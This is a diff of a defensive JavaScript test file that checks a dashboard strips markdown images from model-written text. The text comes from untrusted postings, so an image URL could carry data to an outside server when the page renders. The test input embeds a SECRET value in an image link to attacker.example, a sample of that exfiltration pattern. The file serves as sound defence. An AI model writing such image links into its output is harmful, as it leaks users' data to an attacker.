@@ -1,14 +1,5 @@
-// A markdown image in model-written text must never become an <img>.
-//
-// The dashboard renders reports, job output and assistant replies with
-// react-markdown. Those are text a model wrote from an untrusted posting, and
-// `![x](https://host/p.png?cv=...)` makes the browser fetch that URL the moment
-// the page renders. src/lib/markdown-options.mjs drops the element.
-//
-// Two checks: the option does what it says (and leaves links, tables and text
-// alone), and every <ReactMarkdown> in src/ actually spreads it.
-//
-// Run:  node --test tests/lib/markdown-images.test.mjs
+// A markdown image in model-written text must never become an <img>: the text comes from an untrusted posting, and
+// `![x](https://host/p.png?cv=...)` makes the browser fetch that URL as soon as the page renders.
 
 import { test } from "node:test";
 import assert from "node:assert/strict";
@@ -18,9 +9,8 @@ import { fileURLToPath } from "node:url";
 import { listTree } from "../../../engine/lib/walk-tree.mjs";
 import { noMarkdownImages } from "../../src/lib/markdown-options.mjs";
 
-// With only the root package installed, react and react-markdown are not there.
-// The rendering checks need them, so they skip when they cannot be imported. The source guard at the bottom
-// needs nothing and always runs.
+// With only the root package installed, react is not there, and the rendering checks skip. The source guard at the bottom
+// always runs.
 let render = null;
 try {
   const [{ createElement }, { renderToStaticMarkup }, { default: ReactMarkdown }, { default: remarkGfm }] =
@@ -37,8 +27,7 @@ test("noMarkdownImages asks react-markdown to disallow img", () => {
 });
 
 test("react-markdown renders a markdown image as an <img> unless told not to", { skip: needsReact }, () => {
-  // Proves the next tests are about the option and not about an input that
-  // never produced an image to begin with.
+  // The input does make an image, so the tests below are about the option.
   assert.match(render("![x](https://attacker.example/p.png?cv=SECRET)"), /<img\b[^>]*attacker\.example/);
 });
 
